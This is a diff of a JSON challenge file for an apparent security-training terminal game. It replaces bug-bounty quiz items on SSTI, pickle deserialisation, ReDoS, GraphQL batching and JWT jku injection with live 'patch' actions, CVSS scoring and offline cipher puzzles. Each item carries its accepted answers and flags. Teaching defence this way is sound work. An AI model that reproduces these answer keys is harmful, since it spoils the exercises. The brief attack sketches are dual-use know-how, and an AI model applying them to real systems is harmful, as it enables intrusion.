+        "fs{patch_ci_pr}"
       ],
-      "hint": "Binary framed HTTP version (HTTP/_) used end-to-end without HTTP/1.1 downgrade.",
-      "toolHint": "bounties",
-      "lesson": "Use HTTP/2 end-to-end where possible, reject ambiguous requests containing both Content-Length and Transfer-Encoding, and normalize headers."
+      "actionPatterns": [
+        "^patch\\s+ci\\s+pull_request$"
+      ],
+      "actionExample": "patch ci pull_request",
+      "hint": "Step 1: cat /opt/app/github-ci.yml  |  Step 2: patch ci pull_request",
+      "toolHint": "patch",
+      "lesson": "Never checkout & run untrusted fork code inside a privileged pull_request_target workflow."
     },
     {
       "num": 182,
@@ -3502,16 +5738,23 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #38: OAuth PKCE Missing Code-Interception Defense",
-      "prompt": "Bounty Report #B-38: A mobile app uses OAuth Authorization Code flow without PKCE, allowing a rogue local app on Android/iOS to hijack the custom URI scheme callback code. What 4-letter RFC 7636 extension stops code interception?",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Bounty #38: Live Solidity Reentrancy CEI Patch",
+      "prompt": "[⚡ LIVE ACTION] Audit \"/opt/app/Vault.sol\" (\"cat /opt/app/Vault.sol\") — withdraw() transfers ETH BEFORE zeroing balances! Apply Checks-Effects-Interactions + ReentrancyGuard LIVE via \"patch solidity cei-guard\"!",
       "answers": [
-        "pkce",
-        "s256"
+        "fs{cei_reentrancy_guard}",
+        "fs{patch_sol_cei}"
       ],
-      "hint": "Proof Key for Code Exchange (4 letters, using S256 challenge).",
-      "toolHint": "bounties",
-      "lesson": "Always require OAuth 2.1 PKCE (code_challenge_method=S256) on mobile, SPA, and desktop apps to prevent authorization-code theft."
+      "actionPatterns": [
+        "^patch\\s+solidity\\s+cei-guard$"
+      ],
+      "actionExample": "patch solidity cei-guard",
+      "hint": "Step 1: cat /opt/app/Vault.sol  |  Step 2: patch solidity cei-guard",
+      "toolHint": "patch",
+      "lesson": "Updating state BEFORE external calls (Checks-Effects-Interactions) prevents smart-contract reentrancy drains."
     },
     {
       "num": 183,
@@ -3520,19 +5763,23 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Mobile & Hardware",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #39: Server-Side Template Injection (SSTI) Defense",
-      "prompt": "Bounty Report #B-39: Passing user-controlled text directly into Jinja2 Template(user_input).render() lets \"{{7*7}}\" evaluate to 49 and escalate to RCE. How do you pass user data safely to templates?",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Bounty #39: Live Android Exported Activity Lock",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"apk-inspect fintech_lab.apk\" — InternalVaultWebView sets android:exported=\"true\"! Lock internal Android components LIVE via \"patch android exported=false\"!",
       "answers": [
-        "template variable",
-        "context variable",
-        "sandbox",
-        "never concatenate template",
-        "render_template"
+        "fs{apk_exported_false}",
+        "fs{patch_android_exp}"
       ],
-      "hint": "Pass user strings strictly as data _______ variables (e.g. render_template(\"page.html\", name=user_input)), never as template source!",
-      "toolHint": "bounties",
-      "lesson": "Keep template syntax strictly developer-owned and bind user input exclusively as escaped context data variables."
+      "actionPatterns": [
+        "^patch\\s+android\\s+exported=false$"
+      ],
+      "actionExample": "patch android exported=false",
+      "hint": "Step 1: apk-inspect fintech_lab.apk  |  Step 2: patch android exported=false",
+      "toolHint": "apk-inspect",
+      "lesson": "Set android:exported=\"false\" on internal activities/services/providers unless explicitly required."
     },
     {
       "num": 184,
@@ -3541,16 +5788,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #40: Subdomain Cookie Tossing Defense",
-      "prompt": "Bounty Report #B-40: A compromised blog at blog.company.dev sets a malicious session cookie scoped to Domain=.company.dev, overwriting app.company.dev's login session. Which 8-character cookie prefix guarantees a cookie is host-only, Secure, and Path=/?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "Bounty #40: Live CVSS v3.1 SSRF Cloud Impact Triage",
+      "prompt": "[BOUNTY LOGIC] Score a Scope-Changed Cloud SSRF leaking IAM admin tokens using \"cvss AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N\" and submit the exact numeric Base Score!",
       "answers": [
-        "__host-",
-        "__host"
+        "10.0",
+        "10",
+        "10.0 critical"
       ],
-      "hint": "Starts with two underscores: __Host- (case-sensitive prefix).",
-      "toolHint": "bounties",
-      "lesson": "Prefixing critical session cookies with __Host- forces browsers to enforce Secure, Path=/, and strict host-only scoping."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cvss AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N",
+      "toolHint": "cvss",
+      "lesson": "Scope-Changed unauthenticated cloud credential leaks hit maximum 10.0 Critical severity."
     },
     {
       "num": 185,
@@ -3559,16 +5812,21 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #41: WebSocket Cross-Site Hijacking (CSWSH)",
-      "prompt": "Bounty Report #B-41: A cookie-authenticated wss://api.app.dev/socket ignores the HTTP Upgrade Origin header, letting any malicious website open a live socket as the victim. Which header must the WebSocket server strictly allowlist on handshake?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "Bounty #41: Live Database DSN Security Auditor",
+      "prompt": "[CRYPTO/DB LAB] Run built-in \"dbparse Host=10.10.45.80;Port=5432;Database=prod_vault;SSLMode=disable\" to inspect the insecure database DSN and submit the database name reported!",
       "answers": [
-        "origin",
-        "origin header"
+        "prod_vault",
+        "10.10.45.80:5432"
       ],
-      "hint": "6-letter HTTP request header sent by browsers during WebSocket handshake.",
-      "toolHint": "bounties",
-      "lesson": "Validate the Origin header on WebSocket upgrades AND require a short-lived anti-CSRF ticket or Bearer token."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: dbparse Host=10.10.45.80;Port=5432;Database=prod_vault;SSLMode=disable",
+      "toolHint": "dbparse",
+      "lesson": "Always audit database DSNs for hardcoded credentials and enforce SSLMode=verify-full."
     },
     {
       "num": 186,
@@ -3577,16 +5835,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Bounty Triage Ops",
-      "title": "Bounty #42: ReDoS (Regular Expression DoS) Triage",
-      "prompt": "Bounty Report #B-42: Submitting \"aaaaaaaaaaaaaaaaaaaaaaaaa!\" to an email validator using regex \"^(a+)+$\" freezes the single-threaded Node.js event loop at 100% CPU. Name this 5-letter denial-of-service class.",
+      "category": "Crypto",
+      "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "Unknown Single-Byte XOR Auto-Scored Brute Force",
+      "prompt": "[CRYPTO LAB] An obfuscated C2 config uses an UNKNOWN single-byte XOR key: \"2d 38 10 33 24 39 34 29 39 3e 3f 2e 34 59 5e 5d 34 24 20 16\". Run built-in \"xor-brute <hex>\" to crack it automatically!",
       "answers": [
-        "redos",
-        "catastrophic backtracking"
+        "fs{xor_brute_256_ok}"
       ],
-      "hint": "5-letter acronym: Regular Expression Denial of Service.",
-      "toolHint": "bounties",
-      "lesson": "Avoid nested quantifiers like (a+)+, bound input string length before regex checks, or use linear-time RE2 engines."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: xor-brute <hex bytes> — top-scored English result reveals the key & flag!",
+      "toolHint": "xor-brute",
+      "lesson": "Automated 256-key frequency scoring breaks single-byte XOR payloads in milliseconds offline."
     },
     {
       "num": 187,
@@ -3595,17 +5857,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Bounty Triage Ops",
-      "title": "Bounty #43: Insecure Deserialization RCE (Java/Python)",
-      "prompt": "Bounty Report #B-43: A Flask API loads session cookies with Python pickle.loads(), granting immediate remote code execution to anyone who modifies the cookie. What safe data-only format replaces pickle/Java ObjectInputStream?",
+      "category": "Crypto",
+      "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "RC4 Stream Cipher Decryption Lab",
+      "prompt": "[CRYPTO LAB] Legacy IoT protocol encrypted a diagnostic flag via RC4 (key \"SENTINEL\"): hex \"52 e7 80 c7 5d 6d ab 51 e4 0f 8c 04 6d ff 29 a1 38 37\". Decrypt offline via \"rc4 SENTINEL <hex>\"!",
       "answers": [
-        "json",
-        "signed json",
-        "protobuf"
+        "fs{rc4_legacy_bad}"
       ],
-      "hint": "4-letter data-only interchange format (never deserialize untrusted pickle/YAML.load/ObjectInputStream!).",
-      "toolHint": "bounties",
-      "lesson": "Never call pickle.loads(), yaml.load(), or PHP unserialize() on untrusted input — use strict JSON schemas plus HMAC signing."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: rc4 SENTINEL <hex bytes>",
+      "toolHint": "rc4",
+      "lesson": "RC4 has critical keystream biases and is prohibited in modern TLS/Wi-Fi — migrate to AES-GCM or ChaCha20-Poly1305."
     },
     {
       "num": 188,
@@ -3614,19 +5879,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Bounty Triage Ops",
-      "title": "Bounty #44: GraphQL Batching Brute-Force Bypass",
-      "prompt": "Bounty Report #B-44: A 5-attempt/min HTTP rate limiter on /graphql is bypassed by packing 500 aliased login mutations into ONE single HTTP POST request! What GraphQL defense blocks alias/batch abuse?",
+      "category": "Crypto",
+      "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "ROT18 Alphanumeric Cipher Recovery",
+      "prompt": "[CRYPTO LAB] Incident ticket ID was scrambled with ROT18 (ROT13 letters + ROT5 digits): \"SF{EBG63_QRS_459}\". Decode via \"rot18\"!",
       "answers": [
-        "query cost",
-        "complexity limit",
-        "disable batching",
-        "alias limit",
-        "depth limit"
+        "fs{rot18_def_904}"
       ],
-      "hint": "Enforce GraphQL _____ cost / complexity & alias count limits plus per-operation rate limiting.",
-      "toolHint": "bounties",
-      "lesson": "Count rate limits per GraphQL resolver operation rather than solely per HTTP request, and cap alias count + query complexity."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: rot18 <ciphertext>",
+      "toolHint": "rot18",
+      "lesson": "ROT18 extends ROT13 to rotate decimal digits 0-9 by 5 positions as well."
     },
     {
       "num": 189,
@@ -3635,16 +5901,21 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
-      "title": "Caesar Brute-Force Recovery (Unknown Shift)",
-      "prompt": "Codec Lab -> An intercepted C2 banner was Caesar-shifted by an unknown offset: \"WXYXGWMAXZKBW\". Run built-in \"caesar-brute WXYXGWMAXZKBW\" to spot the readable English phrase!",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "Caesar Brute-Force Unknown Offset",
+      "prompt": "[CRYPTO LAB] C2 banner was Caesar-shifted by an unknown offset: \"WXYXGWMAXZKBW\". Run \"caesar-brute <ciphertext>\" to spot the readable phrase!",
       "answers": [
         "defendthegrid",
         "fs{defendthegrid}"
       ],
-      "hint": "Run built-in tool: caesar-brute <ciphertext> and scan all 25 shifts!",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: caesar-brute <ciphertext>",
       "toolHint": "caesar-brute",
-      "lesson": "Automated Caesar brute-forcing reveals any rotated English keyword in milliseconds without external websites."
+      "lesson": "Automated Caesar brute-forcing reveals rotated indicators instantly offline."
     },
     {
       "num": 190,
@@ -3653,16 +5924,21 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
-      "title": "HMAC-SHA256 Webhook Integrity Check",
-      "prompt": "Codec Lab -> Verify your understanding of webhook signing! Use TerminalDeck's built-in \"hmac fs-key webhook-ok\" tool and submit the first 8 hex characters of the computed HMAC-SHA256 digest.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "HMAC-SHA256 Webhook Integrity Verification",
+      "prompt": "[CRYPTO LAB] Run built-in \"hmac fs-key webhook-ok\" and submit the first 8 lowercase hex characters of the computed HMAC-SHA256 signature!",
       "answers": [
         "f458480d",
         "f458480dbbf259b532638370a1281e4a9787e2363b345930cd9a4fb017298e13"
       ],
-      "hint": "Run built-in tool: hmac fs-key webhook-ok -> submit first 8 hex characters!",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: hmac fs-key webhook-ok -> submit first 8 hex characters!",
       "toolHint": "hmac",
-      "lesson": "Keyed HMAC-SHA256 guarantees both integrity and authenticity — unlike plain SHA-256, an attacker without the secret key cannot forge a valid tag."
+      "lesson": "Keyed HMAC-SHA256 guarantees both integrity and authenticity against forging."
     },
     {
       "num": 191,
@@ -3671,18 +5947,20 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Bounty Triage Ops",
-      "title": "Bounty #45: Smart Contract Reentrancy Defense (Web3)",
-      "prompt": "Bounty Report #B-45: A Solidity vault transfers ETH via call{value: bal}(\"\") BEFORE setting balances[msg.sender] = 0, letting a malicious fallback drain the entire treasury. Name the 3-word Solidity defensive pattern (Checks-_______-Interactions).",
+      "category": "Crypto",
+      "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Base85 / ASCII85 Obfuscated Config Unwrap",
+      "prompt": "[CRYPTO LAB] Firmware loader packed an ASCII85 string: \"7T4Y\";aX,J3&P&:5sfu\". Decode offline with \"b85dec\"!",
       "answers": [
-        "checks-effects-interactions",
-        "cei",
-        "reentrancyguard",
-        "checks effects interactions"
+        "fs{ascii85_lab}"
       ],
-      "hint": "Update state BEFORE external calls: Checks-_______-Interactions (or ReentrancyGuard).",
-      "toolHint": "bounties",
-      "lesson": "Enforcing Checks-Effects-Interactions + OpenZeppelin ReentrancyGuard eliminates classic Web3 reentrancy drains."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: b85dec <string>",
+      "toolHint": "b85dec",
+      "lesson": "ASCII85/Base85 packs 4 bytes into 5 printable characters and appears in PDFs, PostScript, and Git patches."
     },
     {
       "num": 192,
@@ -3691,15 +5969,20 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Bounty Triage Ops",
-      "title": "Bounty #46: GitHub Actions pull_request_target Pwn Request",
-      "prompt": "Bounty Report #B-46: A CI workflow uses trigger \"pull_request_target\" and then checks out and runs npm install on untrusted fork PR code with write GITHUB_TOKEN secrets! Which safer trigger runs fork PRs read-only without repo secrets?",
+      "category": "Crypto",
+      "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Brutal",
+      "title": "Base58 Wallet / Token Format Decode",
+      "prompt": "[CRYPTO LAB] Forensic dump revealed a Base58-encoded tag: \"6rjzQDBU2mSX6Xqrck\". Decode offline via \"b58dec\"!",
       "answers": [
-        "pull_request"
+        "fs{base58_ok}"
       ],
-      "hint": "Standard 12-character GitHub Actions PR trigger without \"_target\".",
-      "toolHint": "bounties",
-      "lesson": "Never checkout and execute untrusted fork code inside a privileged pull_request_target workflow; use read-only pull_request triggers."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: b58dec <string>",
+      "toolHint": "b58dec",
+      "lesson": "Base58 drops visually ambiguous characters (0, O, I, l) and is standard across crypto addresses and keys."
     },
     {
       "num": 193,
@@ -3708,17 +5991,20 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Bounty Triage Ops",
-      "title": "Bounty #47: Android Exported Activity / ContentProvider Leak",
-      "prompt": "Bounty Report #B-47: A banking Android APK sets android:exported=\"true\" on an internal WebView activity without permission guards, letting malware apps steal auth tokens. What attribute value locks internal Android components?",
+      "category": "Crypto",
+      "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Cisco Type-7 Router Password Audit",
+      "prompt": "[CRYPTO LAB] Legacy router backup exposed a weak Cisco Type-7 secret: \"02050D480809\". Decrypt it offline via \"cisco7 02050D480809\" to prove why Type-7 must be replaced with Type-9 scrypt!",
       "answers": [
-        "false",
-        "android:exported=\"false\"",
-        "exported=false"
+        "cisco"
       ],
-      "hint": "Boolean value: android:exported=\"_____\" (plus explicit signature-level permissions).",
-      "toolHint": "bounties",
-      "lesson": "Set android:exported=\"false\" on all internal activities, services, broadcast receivers, and content providers unless explicitly required."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cisco7 02050D480809",
+      "toolHint": "cisco7",
+      "lesson": "Cisco Type-7 uses a fixed 53-byte Vigenere-XOR key table — replace it with enable algorithm-type scrypt."
     },
     {
       "num": 194,
@@ -3727,16 +6013,20 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Bounty Triage Ops",
-      "title": "Bounty #48: Cache Deception Profile Token Theft",
-      "prompt": "Bounty Report #B-48: Tricking a logged-in user to visit \"/account/settings/avatar.css\" causes a misconfigured CDN to cache their private HTML profile page as a public static stylesheet! Name this 3-word attack (Web _____ Deception).",
+      "category": "Crypto",
+      "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Brutal",
+      "title": "A1Z26 Numeric Substitution Decode",
+      "prompt": "[CRYPTO LAB] Steganographic ticket note hides an A1Z26 numeric code: \"23 8 9 20 5 8 1 20 4 5 22\". Decode offline via \"a1z26-dec\"!",
       "answers": [
-        "web cache deception",
-        "cache deception"
+        "whitehatdev"
       ],
-      "hint": "Three words: Web _____ Deception.",
-      "toolHint": "bounties",
-      "lesson": "Send Cache-Control: private, no-store on all authenticated responses and configure CDNs to respect origin Cache-Control over URL extensions."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: a1z26-dec 23 8 9 20 5 8 1 20 4 5 22",
+      "toolHint": "a1z26-dec",
+      "lesson": "A1Z26 maps A=1..Z=26 and frequently appears as a layer inside multi-stage CTF puzzles."
     },
     {
       "num": 195,
@@ -3745,19 +6035,20 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Bounty Triage Ops",
-      "title": "Bounty #49: JWT jku / kid Header Injection Defense",
-      "prompt": "Bounty Report #B-49: A backend fetches the public JWK key dynamically from whatever URL appears in the JWT \"jku\" header (or loads SQL/file paths from \"kid\"), letting attackers sign forged admin tokens with their own key! How do you fix jku/kid injection?",
+      "category": "Crypto",
+      "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Polybius 5x5 Grid Cipher Decode",
+      "prompt": "[CRYPTO LAB] Legacy field dispatch uses Polybius coordinates: \"13 54 12 15 42 14 15 13 25\". Decode offline via \"polybius-dec\"!",
       "answers": [
-        "pin jwks",
-        "allowlist jku",
-        "ignore jku",
-        "static key",
-        "validate kid"
+        "cyberdeck"
       ],
-      "hint": "Ignore untrusted jku URLs, pin trusted local/allowlisted JWKS endpoints, and strictly ________ kid against an allowlist.",
-      "toolHint": "bounties",
-      "lesson": "Never fetch cryptographic verification keys from attacker-controlled JWT header URLs (jku/x5u) or pass kid into raw file/SQL lookups."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: polybius-dec 13 54 12 15 42 14 15 13 25",
+      "toolHint": "polybius-dec",
+      "lesson": "Polybius squares encode letters into 2-digit row/column pairs (11..55)."
     },
     {
       "num": 196,
@@ -3766,17 +6057,21 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #50: CVSS v3.1 Scope-Changed XSS Scoring",
-      "prompt": "Bounty Report #B-50: Run TerminalDeck's built-in CVSS v3.1 engine on a Stored XSS affecting victim browsers (\"cvss AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N\"). Submit the exact numeric Base Score (e.g. 5.4).",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Brutal",
+      "title": "Bounty #50: CVSS v3.1 Scope-Changed Stored XSS",
+      "prompt": "[BOUNTY LOGIC] Score a Stored XSS affecting victim browsers via \"cvss AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N\" and submit the exact numeric Base Score!",
       "answers": [
         "5.4",
-        "5.4 medium",
-        "medium 5.4"
+        "5.4 medium"
       ],
-      "hint": "Run built-in tool: cvss AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cvss AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N",
       "toolHint": "cvss",
-      "lesson": "Understanding Scope Changed (S:C) accurately distinguishes browser-impacting XSS bugs from server-only vulnerabilities during triage."
+      "lesson": "Scope Changed (S:C) distinguishes browser-executing XSS bugs from server-only issues accurately."
     },
     {
       "num": 197,
@@ -3785,16 +6080,21 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
-      "title": "Quad-Layer Cipher Boss (Base32 -> Rev -> ROT47)",
-      "prompt": "Codec Lab Boss -> Intercepted vault shard layered 3 times: \"JYSCI7TRGBZHI436OIYHG4BGEJGCI5I=\". Chain b32dec -> rev -> rot47 inside TerminalDeck!",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Quad-Layer Boss (Base32 -> Rev -> ROT47)",
+      "prompt": "[CRYPTO BOSS] Intercepted vault shard layered 3 times: \"JYSCI7TRGBZHI436OIYHG4BGEJGCI5I=\". Chain b32dec -> rev -> rot47!",
       "answers": [
         "fs{quad_codec_boss}",
         "quad_codec_boss"
       ],
-      "hint": "Chain built-in tools: b32dec <tok> -> rev <out> -> rot47 <out>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: b32dec <tok> -> rev <out> -> rot47 <out>",
       "toolHint": "b32dec",
-      "lesson": "Chaining Base32, reversal, and ROT47 offline inside TerminalDeck builds real-world malware deobfuscation muscle memory."
+      "lesson": "Chaining Base32, reversal, and ROT47 offline builds real malware deobfuscation speed."
     },
     {
       "num": 198,
@@ -3803,16 +6103,21 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Brutal",
       "title": "JWT + Vigenere Multi-Stage Bounty Artifact",
-      "prompt": "Elite Artifact -> JWT: \"eyJhbGciOiJFZERTQSIsIm9wIjoiQk9VTlRZLTE5OCJ9.eyJzaWciOiJSTFpTRVVNWkJGWlhGQUcifQ.ok\". Decode JWT (\"jwtdec\") then run \"vigenere-dec SHIELD <sig>\"!",
+      "prompt": "[CRYPTO BOSS] JWT: \"eyJhbGciOiJFZERTQSIsIm9wIjoiQk9VTlRZLTE5OCJ9.eyJzaWciOiJSTFpTRVVNWkJGWlhGQUcifQ.ok\". Run \"jwtdec\" then \"vigenere-dec SHIELD <sig>\"!",
       "answers": [
         "zerotrustbounty",
         "fs{zerotrustbounty}"
       ],
-      "hint": "Run: jwtdec <jwt> -> vigenere-dec SHIELD <sig>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: jwtdec <jwt> -> vigenere-dec SHIELD <sig>",
       "toolHint": "jwtdec",
-      "lesson": "Combining structured token inspection with cipher analysis mimics real incident response on obfuscated C2/API payloads."
+      "lesson": "Combining structured token parsing with classical cipher analysis mirrors real C2 triage."
     },
     {
       "num": 199,
@@ -3821,16 +6126,21 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
-      "title": "Repeating-Key XOR + Base64 Payload Triage",
-      "prompt": "Elite Artifact -> Captured hex stream XORed with key \"APEX\" over Base64: \"13 3c 0b 6f 10 61 0f 02 14 16 17 08 19 60 13 17 13 60 29 17 13 05 13 0b 27 01 78 65\". Chain \"xor APEX <hex>\" -> \"b64dec <out>\"!",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Repeating-Key XOR + Base64 Payload Boss",
+      "prompt": "[CRYPTO BOSS] Captured hex stream XORed with key \"APEX\" over Base64: \"13 3c 0b 6f 10 61 0f 02 14 16 17 08 19 60 13 17 13 60 29 17 13 05 13 0b 27 01 78 65\". Chain \"xor APEX <hex>\" -> \"b64dec <out>\"!",
       "answers": [
         "fs{crypto_engineer}",
         "crypto_engineer"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Chain: xor APEX <hex> -> b64dec <output>",
       "toolHint": "xor",
-      "lesson": "Deobfuscating multi-stage XOR + Base64 loaders cleanly offline is a core skill for malware analysts and DFIR responders."
+      "lesson": "Deobfuscating multi-stage XOR + Base64 loaders offline protects sensitive client IOCs."
     },
     {
       "num": 200,
@@ -3839,16 +6149,21 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Grandmaster Finale // World Key",
-      "title": "BIG ARENA CAPSTONE (200/210): World Master Key Synthesis",
-      "prompt": "ULTIMATE CIPHER SYNTHESIS: Unwrap the multi-layer World Master Key \"fVdPSUxEXzAwMl9JVkdIWk5XTVpJVHtIVQ==\" (b64dec -> rev -> atbash) using TerminalDeck's offline Codec Lab!",
+      "category": "Crypto",
+      "domain": "Crypto Finale",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Brutal",
+      "title": "Cipher Capstone (Base64 -> Rev -> Atbash)",
+      "prompt": "[CRYPTO BOSS] Unwrap the World Key Shard \"fVdPSUxEXzAwMl9JVkdIWk5XTVpJVHtIVQ==\" (b64dec -> rev -> atbash) offline!",
       "answers": [
         "fs{grandmaster_200_world}",
         "grandmaster_200_world"
       ],
-      "hint": "Chain: b64dec <token> -> rev <out> -> atbash <out> -> flag <result>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: b64dec <token> -> rev <out> -> atbash <out>",
       "toolHint": "b64dec",
-      "lesson": "Chaining multi-layer decodings offline in TerminalDeck without pasting secrets into external websites is essential OPSEC for senior analysts."
+      "lesson": "Offline cryptographic workflows ensure zero operational leakage during high-stakes investigations."
     },
     {
       "num": 201,
@@ -3857,17 +6172,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Misc",
       "domain": "VPN Setup & Lab Ops",
-      "title": "Lab VPN #01 — WireGuard Default UDP Port",
-      "prompt": "Before accessing isolated Virtual Cyber-Range VMs (10.10.x.x), professionals establish a WireGuard VPN tunnel (run \"vpn-guide\" & \"vpn-gen\"). What is WireGuard's standard UDP listening port?",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Lab VPN #01 — Generate WireGuard Split-Tunnel Config",
+      "prompt": "[⚡ LIVE ACTION] Generate your Cyber-Range WireGuard split-tunnel profile LIVE right now by running \"vpn-gen wireguard\" (auto-verifies without typing \"flag\"!).",
       "answers": [
-        "51820",
-        "udp/51820",
-        "port 51820"
+        "fs{vpn_gen_wg}"
       ],
-      "hint": "Run \"vpn-guide\" or \"vpn-gen wireguard\" inside TTY0 to inspect the Endpoint port.",
-      "toolHint": "vpn-guide",
-      "lesson": "WireGuard operates silently over UDP/51820 by default and drops unauthenticated packets without replying, thwarting port scanners."
+      "actionPatterns": [
+        "^vpn-gen(\\s+wireguard)?$"
+      ],
+      "actionExample": "vpn-gen wireguard",
+      "hint": "Execute live command: vpn-gen wireguard",
+      "toolHint": "vpn-gen",
+      "lesson": "Reviewing [Interface] Address/DNS and [Peer] AllowedIPs before bringing up a tunnel prevents routing mistakes."
     },
     {
       "num": 202,
@@ -3876,17 +6196,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Misc",
       "domain": "VPN Setup & Lab Ops",
-      "title": "Lab VPN #02 — Split-Tunnel Subnet Directive",
-      "prompt": "When configuring a Cyber-Range WireGuard .conf file so ONLY 10.10.0.0/16 lab traffic routes through the VPN (instead of hijacking your home internet), which [Peer] directive specifies routed subnets?",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Lab VPN #02 — Generate OpenVPN AES-256-GCM Profile",
+      "prompt": "[⚡ LIVE ACTION] Generate an authenticated OpenVPN (.ovpn) cyber-range profile LIVE right now by running \"vpn-gen openvpn\"!",
       "answers": [
-        "allowedips",
-        "allowed_ips",
-        "allowed ips"
+        "fs{vpn_gen_ovpn}"
       ],
-      "hint": "Inspect the [Peer] section from \"vpn-gen wireguard\" — starts with Allowed...",
+      "actionPatterns": [
+        "^vpn-gen\\s+openvpn$"
+      ],
+      "actionExample": "vpn-gen openvpn",
+      "hint": "Execute live command: vpn-gen openvpn",
       "toolHint": "vpn-gen",
-      "lesson": "AllowedIPs = 10.10.0.0/16 creates a clean split-tunnel for HackTheBox-style Cyber-Range training without breaking host internet routing."
+      "lesson": "OpenVPN 2.6+ with AES-256-GCM provides confidentiality and cryptographic integrity in one pass."
     },
     {
       "num": 203,
@@ -3895,16 +6220,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Misc",
       "domain": "VPN Setup & Lab Ops",
-      "title": "Lab VPN #03 — Linux WireGuard Bring-Up Command",
